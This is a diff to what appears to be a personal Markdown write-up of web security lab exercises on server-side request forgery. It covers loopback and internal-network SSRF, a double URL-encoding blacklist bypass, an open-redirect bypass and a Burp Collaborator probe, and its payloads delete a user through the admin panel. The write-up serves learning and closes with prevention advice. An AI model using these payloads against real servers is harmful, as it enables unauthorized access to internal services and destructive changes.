@@ -10,10 +10,10 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 - **Basic SSRF:** the fetched host and path are fully attacker-controlled (e.g. `http://localhost/admin`), reaching loopback-only functions.
 - **SSRF against internal networks:** the server can be made to scan private ranges (e.g. `192.168.0.0/24`) and reach other back-end systems from its trusted position.
-- **Blacklist filters:** blocked strings such as `localhost` or `/admin` can be bypassed when the filter and the fetcher interpret the URL differently — for example, double URL-encoding that the back-end decodes twice.
-- **Bypass via open redirection:** an allowed host that redirects to an internal address passes the initial check — remaining lab (todo).
-- **Blind SSRF:** the response is not returned to the attacker; only an out-of-band interaction (e.g. Burp Collaborator) reveals the request — remaining lab (todo).
-- **Prevention:** allowlist permitted hosts and schemes, never rely on a blacklist; block loopback, private, and link-local addresses at request time, re-validate redirects, and protect cloud metadata endpoints (e.g. IMDSv2).
+- **Blacklist filters:** blocked strings such as `localhost` or `/admin` can be bypassed when the filter and the fetcher interpret the URL differently. For example, double URL-encoding is decoded twice by the back-end.
+- **Bypass via open redirection:** an allowed host that redirects to an internal address passes the initial check. This is the remaining lab (todo).
+- **Blind SSRF:** the response is not returned to the attacker. Only an out-of-band interaction (e.g. Burp Collaborator) reveals the request. This is the remaining lab (todo).
+- **Prevention:** allowlist permitted hosts and schemes, never rely on a blacklist. Block loopback, private, and link-local addresses at request time, re-validate redirects, and protect cloud metadata endpoints (e.g. IMDSv2).
 
 ---
 
@@ -22,26 +22,16 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 **What I did:**
 
-1. Opened a product page and clicked **Check stock** — page showed `482 units` (London).
+1. Opened a product page and clicked **Check stock**. Page showed `482 units` (London).
 2. Intercepted `POST /product/stock`. Default body starts with `stockApi=http://stock.weliketoshop.net:8080/…`.
 3. Tested `stockApi=http://localhost/` → homepage rendered.
 4. Used Burp's “Show response in browser” action.
-5. Baseline — requested `/admin` directly from browser → `401 Unauthorized`.
+5. Baseline. Requested `/admin` directly from browser → `401 Unauthorized`.
 6. Pointed stock check at `http://localhost/admin` → admin panel returned.
 7. Found deletion endpoint: `GET /admin/delete?username=carlos` → `401` direct.
 8. Sent delete through SSRF: `stockApi=http://localhost/admin/delete?username=carlos` → `302 Found`, `Location: /admin`.
-9. Lab banner confirms “Solved”.
 
-**Why it worked:** the admin interface accepts requests “from loopback” (page text visible), and the stock check makes the server fetch attacker-controlled URLs — so `http://localhost/admin…` arrives as a trusted loopback request.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `stockApi=http://localhost/` | Homepage rendered |
-| 2 | `stockApi=http://localhost/admin` | Admin panel returned |
-| 3 | `stockApi=http://localhost/admin/delete?username=carlos` | `302 Found`, `Location: /admin` |
-| 4 | Direct `GET /admin/delete?username=carlos` | `401 Unauthorized` |
+**Why it worked:** the admin interface accepts requests “from loopback” (page text visible), and the stock check makes the server fetch attacker-controlled URLs. So `http://localhost/admin…` arrives as a trusted loopback request.
 
 **Screenshots:**
 
@@ -79,7 +69,7 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 ![stockApi=http://localhost/admin/delete?username=carlos → 302, Location: /admin](images/01-basic-ssrf-against-local-server/18-ssrf-delete-request.png)
 
-![Banner “Solved”, “User deleted successfully!”, Users: wiener only](images/01-basic-ssrf-against-local-server/19-solved.png)
+![“User deleted successfully!”, Users: wiener only](images/01-basic-ssrf-against-local-server/19-completed.png)
 
 </details>
 
@@ -98,18 +88,8 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 6. Payload **48** stands out: `200`/3376 vs neighbours `500`/2581 → admin panel on `192.168.0.48:8080`.
 7. Request line shows delete path `/admin/delete?username=carlos` on `.48:8080`.
 8. Sent delete through SSRF: `stockApi=http://192.168.0.48:8080/admin/delete?username=carlos` → `302`.
-9. Lab banner confirms completion.
 
-**Why it worked:** the stock check fetches an attacker-controlled URL server-side, so I could port-scan the internal `192.168.0.0/24` from the server's position and reach the unauthenticated admin service on `.48:8080` — a host my browser cannot route to directly.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `stockApi=http://127.0.0.1` | `500` error |
-| 2 | `stockApi=http://192.168.0.1:8080/admin` | `400 Missing parameter` |
-| 3 | `stockApi=http://192.168.0.X:8080/admin` (Intruder scan X=1..255) | X=48 → `200`/3376 |
-| 4 | `stockApi=http://192.168.0.48:8080/admin/delete?username=carlos` | `302` redirect |
+**Why it worked:** the stock check fetches an attacker-controlled URL server-side, so I could port-scan the internal `192.168.0.0/24` from the server's position and reach the unauthenticated admin service on `.48:8080`. A host my browser cannot route to directly.
 
 **Screenshots:**
 
@@ -125,7 +105,7 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 ![Intruder Sniper + Numbers payload, request count 255, template …192.168.0.X:8080/admin](images/02-basic-ssrf-against-another-back-end-system/06-intruder-scan-192-168-0-x-8080.png)
 
-![Intruder results — payload 48 → 200/3376 vs others 500/2581; admin panel (wiener, carlos)](images/02-basic-ssrf-against-another-back-end-system/07-intruder-result-payload-48-admin-panel.png)
+![Intruder results — payload 48 → 200/3376 vs others 500/2581. Admin panel (wiener, carlos)](images/02-basic-ssrf-against-another-back-end-system/07-intruder-result-payload-48-admin-panel.png)
 
 ![Burp dialog “Show response in browser” with burpsuite/show/1/… URL](images/02-basic-ssrf-against-another-back-end-system/08-burp-show-response-in-browser.png)
 
@@ -133,7 +113,7 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 ![stockApi=http://192.168.0.48:8080/admin/delete?username=carlos → 302, Location: …/admin](images/02-basic-ssrf-against-another-back-end-system/10-ssrf-delete-carlos-302.png)
 
-![“Congratulations, you solved the lab!”](images/02-basic-ssrf-against-another-back-end-system/11-solved.png)
+![“Congratulations, you completed the lab!”](images/02-basic-ssrf-against-another-back-end-system/11-completed.png)
 
 </details>
 
@@ -144,19 +124,15 @@ Server-side request forgery (SSRF) is a vulnerability that occurs when an applic
 
 **What I did:**
 
-Status: Todo — not solved yet. Requires Burp Collaborator (Burp Suite Professional) to detect out-of-band interactions.
+Status: Todo (not done yet). Requires Burp Collaborator (Burp Suite Professional) to detect out-of-band interactions.
 
-**Why it worked:** the response is not returned to the attacker; only an out-of-band interaction (e.g. Burp Collaborator DNS/HTTP lookup) reveals that the server made the request.
+1. Send `stockApi=http://BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/` → interaction received in Collaborator (planned).
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `stockApi=http://BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/` | Collaborator interaction received |
+**Why it worked:** the response is not returned to the attacker. Only an out-of-band interaction (e.g. Burp Collaborator DNS/HTTP lookup) reveals that the server made the request.
 
 **Screenshots:**
 
-None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/`.
+None yet.
 
 </details>
 
@@ -170,30 +146,12 @@ None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/
 1. Opened a product page and clicked **Check stock**.
 2. Intercepted `POST /product/stock`. Original body points at `stock.weliketoshop.net:8080`.
 3. Tested `stockApi=http://localhost/` → `400` “External stock check blocked for security reasons” (blacklist active).
-4. Bypassed the blacklist using double URL-encoding: `stockApi=http://Local%2568ost/` — `%2568` decodes to `%68` then to `h`, so the raw request avoids the literal `localhost` but the back-end resolves it to `http://localhost/`. Homepage fetched.
+4. Bypassed the blacklist using double URL-encoding: `stockApi=http://Local%2568ost/`. `%2568` decodes to `%68` then to `h`, so the raw request avoids the literal `localhost` but the back-end resolves it to `http://localhost/`. Homepage fetched.
 5. Tested `stockApi=http://local%2568ost/admin/` → still `400` blocked (blacklist caught `/admin` after one decode).
-6. Double-encoded `a` in `admin`: `stockApi=http://Local%2568ost/%2561dmin/` — `%2561` decodes to `%61` then to `a`. Admin panel returned.
+6. Double-encoded `a` in `admin`: `stockApi=http://Local%2568ost/%2561dmin/`. `%2561` decodes to `%61` then to `a`. Admin panel returned.
 7. Applied the same double-encoding to the delete endpoint: `stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos` → `302` redirect back to `/admin`.
-8. Lab banner: “Congratulations, you solved the lab!”
 
-**Why it worked:** the blacklist matched the literal strings `localhost` and `/admin` after at most one decode, while the back-end decoded twice. Double-encoding one letter in each blocked string (`h` → `%2568`, `a` → `%2561`) kept the literal blocked words out of the raw request but still resolved to `http://localhost/admin` server-side.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `stockApi=http://localhost/` | `400` “External stock check blocked” |
-| 2 | `stockApi=http://Local%2568ost/` | Homepage rendered (double-decode) |
-| 3 | `stockApi=http://local%2568ost/admin/` | `400` blocked |
-| 4 | `stockApi=http://Local%2568ost/%2561dmin/` | Admin panel rendered |
-| 5 | `stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos` | `302`, `Location: /admin` |
-
-**Decoding chain:**
-
-| Raw | 1st decode | 2nd decode | Result |
-|-----|-----------|-----------|--------|
-| `%2568` | `%68` | `h` | `localhost` |
-| `%2561` | `%61` | `a` | `admin` |
+**Why it worked:** the blacklist matched the literal strings `localhost` and `/admin` after at most one decode, while the back-end decoded twice. Double-encoding one letter in each blocked string (`h` → `%2568`, `a` → `%2561`) kept the literal blocked words out of the raw request but still mapped to `http://localhost/admin` server-side.
 
 **Screenshots:**
 
@@ -217,7 +175,7 @@ None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/
 
 ![stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos → 302, Location: /admin](images/04-ssrf-with-blacklist-based-input-filter/10-ssrf-delete-carlos-302.png)
 
-![“Congratulations, you solved the lab!”](images/04-ssrf-with-blacklist-based-input-filter/11-solved.png)
+![“Congratulations, you completed the lab!”](images/04-ssrf-with-blacklist-based-input-filter/11-completed.png)
 
 </details>
 
@@ -229,21 +187,12 @@ None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/
 **What I did:**
 
 1. Found open redirect `path` parameter on `/product/nextProduct?currentProductId=16&path=...` (Com-Tool product page).
-2. Direct redirect to `http://192.168.0.12/` returned `302 Found` but connection failed — internal IP blocked.
-3. Used `http://imoon07.github.io/` as open redirector — `302` then `301 Moved Permanently` bypasses filter.
-4. Sent SSRF via stock API to `http://192.168.0.12:8080/admin` — reached admin panel with wiener/carlos.
-5. Deleted carlos via `http://192.168.0.12:8080/admin/delete?username=carlos` — lab solved.
+2. `GET /product/nextProduct?currentProductId=16&path=http://192.168.0.12/` → `302 Found`, connection failed (internal IP blocked).
+3. `GET /product/nextProduct?currentProductId=16&path=http://imoon07.github.io/` → `302` then `301 Moved Permanently` (filter bypassed).
+4. `POST /product/stock` with `stockApi=/product/nextProduct?currentProductId=16&path=http://192.168.0.12:8080/admin` → admin panel (wiener, carlos).
+5. `POST /product/stock` with `stockApi=/product/nextProduct?currentProductId=16&path=http://192.168.0.12:8080/admin/delete?username=carlos` → `User deleted successfully!`
 
-**Why it worked:** allowed host `imoon07.github.io` redirecting to internal address passes allowlist check; open redirect lets server-side fetcher reach `192.168.0.12:8080` indirectly.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `GET /product/nextProduct?currentProductId=16&path=http://192.168.0.12/` | `302 Found` → blocked (network unreachable) |
-| 2 | `GET /product/nextProduct?currentProductId=16&path=http://imoon07.github.io/` | `302 Found` → `301 Moved Permanently` |
-| 3 | `POST /product/stock` `stockApi=/product/nextProduct?currentProductId=16&path=http://192.168.0.12:8080/admin` | Admin panel — wiener, carlos |
-| 4 | `POST /product/stock` `stockApi=/product/nextProduct?currentProductId=16&path=http://192.168.0.12:8080/admin/delete?username=carlos` | `User deleted successfully!` — lab solved |
+**Why it worked:** allowed host `imoon07.github.io` redirecting to internal address passes allowlist check. Open redirect lets server-side fetcher reach `192.168.0.12:8080` indirectly.
 
 **Screenshots:**
 
@@ -273,7 +222,7 @@ None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/
 
 ![Repeater delete carlos success](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/13-repeater-delete-carlos-success.png)
 
-![Lab solved banner](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/14-lab-solved.png)
+![carlos deleted successfully](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/14-lab-completed.png)
 
 </details>
 
@@ -282,7 +231,7 @@ None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/
 <details>
 <summary>6. Blind SSRF with Shellshock exploitation</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 Screenshots: none yet.
 
@@ -293,20 +242,8 @@ Screenshots: none yet.
 <details>
 <summary>7. SSRF with whitelist-based input filter</summary>
 
-**What I did:**
+Status: Todo (not done yet).
 
-Status: Todo — not solved yet.
-
-**Why it worked:** an allowlist restricts which hosts can be fetched; bypass requires finding an allowed host that can reach internal resources — remaining lab (todo).
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `stockApi=http://whitelisted-host.com/` | Allowed by whitelist |
-
-**Screenshots:**
-
-None yet — screenshots go in `images/07-ssrf-with-whitelist-based-input-filter/`.
+Screenshots: none yet.
 
 </details>
